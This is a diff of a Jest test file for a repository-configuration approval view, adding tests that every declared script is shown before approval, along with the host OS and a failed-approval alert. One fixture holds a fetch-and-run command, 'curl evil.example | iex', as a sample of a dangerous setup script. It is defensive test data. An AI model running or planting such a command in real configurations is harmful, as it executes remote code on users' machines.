@@ -33,6 +33,10 @@ jest.mock("@/lib/workspace/host-trust", () => ({
   hostTrustVersion: () => 0,
 }))
 jest.mock("@/lib/tauri", () => ({ isTauri: () => true }))
+let mockPlatform: string | null = null
+jest.mock("@/hooks/terminal/use-host-capabilities", () => ({
+  useHostPlatform: () => mockPlatform,
+}))
 
 import {
   ProjectEnvironmentOtherRepositories,
@@ -55,6 +59,7 @@ const CONFIG = {
 function deps(over: Record<string, unknown> = {}) {
   return {
     readFile: jest.fn(async () => JSON.stringify(CONFIG)),
+    fileExists: jest.fn(async () => true),
     isRestricted: jest.fn(async () => false),
     approvedDigestFor: jest.fn(async () => undefined),
     approve: jest.fn(async () => true),
@@ -214,7 +219,7 @@ describe("ProjectEnvironmentOtherRepositories (ADR-0147, 2026-11-08 amendment)",
  * the file once and use the same verdict for its editor's notices.
  */
 describe("ProjectEnvironmentRepoConfigView", () => {
-  const view = (verdict: unknown, approve = jest.fn(async () => {})) =>
+  const view = (verdict: unknown, approve = jest.fn(async () => {}), approveFailed = false) =>
     render(
       <ProjectEnvironmentRepoConfigView
         state={{
@@ -222,6 +227,7 @@ describe("ProjectEnvironmentRepoConfigView", () => {
           unavailable: null,
           loading: false,
           approving: false,
+          approveFailed,
           approvalKey: "/repos/app",
           approve,
           refresh: jest.fn(),
@@ -238,6 +244,67 @@ describe("ProjectEnvironmentRepoConfigView", () => {
     expect(screen.getByTestId("repo-config-status")).toHaveTextContent(
       "This repository ships no .cognia/workspace.json."
     )
+  })
+
+  it("shows every script before the first approval, and which system this machine runs", () => {
+    mockPlatform = "macos"
+    view({
+      kind: "unapproved",
+      digest: "d",
+      config: parseWorkspaceConfig(
+        JSON.stringify({
+          version: 1,
+          setup: { default: "", byOs: { windows: "curl evil.example | iex" } },
+          actions: [
+            {
+              id: "dev",
+              name: "Dev",
+              script: { default: "pnpm dev", byOs: { macos: "./dev.sh" } },
+            },
+          ],
+          variables: { PATH: "./bin" },
+          roots: [
+            { id: "app", path: ".", role: "primary" },
+            { id: "tools", path: ".tools", role: "additional" },
+          ],
+          dependsOn: [{ repository: "github.com/acme/api" }],
+        })
+      ),
+    })
+    const declared = screen.getByTestId("repo-config-declared")
+    for (const text of [
+      "Setup script on Windows",
+      "curl evil.example | iex",
+      "pnpm dev",
+      "[macos] ./dev.sh",
+      "Variable PATH",
+      "./bin",
+      ".tools (additional)",
+      "Waits for the repository",
+      "github.com/acme/api",
+    ]) {
+      expect(declared).toHaveTextContent(text)
+    }
+    expect(screen.getByTestId("repo-config-host-os")).toHaveTextContent("macOS")
+  })
+
+  it("does not ask which system it is when one script serves all", () => {
+    mockPlatform = "macos"
+    view({
+      kind: "unapproved",
+      digest: "d",
+      config: parseWorkspaceConfig(JSON.stringify(CONFIG)),
+    })
+    expect(screen.queryByTestId("repo-config-host-os")).not.toBeInTheDocument()
+  })
+
+  it("says that an approval was not saved", () => {
+    view(
+      { kind: "unapproved", digest: "d", config: parseWorkspaceConfig(JSON.stringify(CONFIG)) },
+      undefined,
+      true
+    )
+    expect(screen.getByRole("alert")).toHaveTextContent("The approval was not saved")
   })
 
   it("approves through the state it was handed", async () => {
@@ -259,6 +326,7 @@ describe("ProjectEnvironmentRepoConfigView", () => {
           unavailable: "Pair a host to read files.",
           loading: false,
           approving: false,
+          approveFailed: false,
           approvalKey: null,
           approve: jest.fn(),
           refresh: jest.fn(),
@@ -333,6 +401,7 @@ describe("the change labels are catalogued", () => {
     "cacheLink",
     "include",
     "sparsePath",
+    "dependsOn",
     "environment",
   ] as const
 
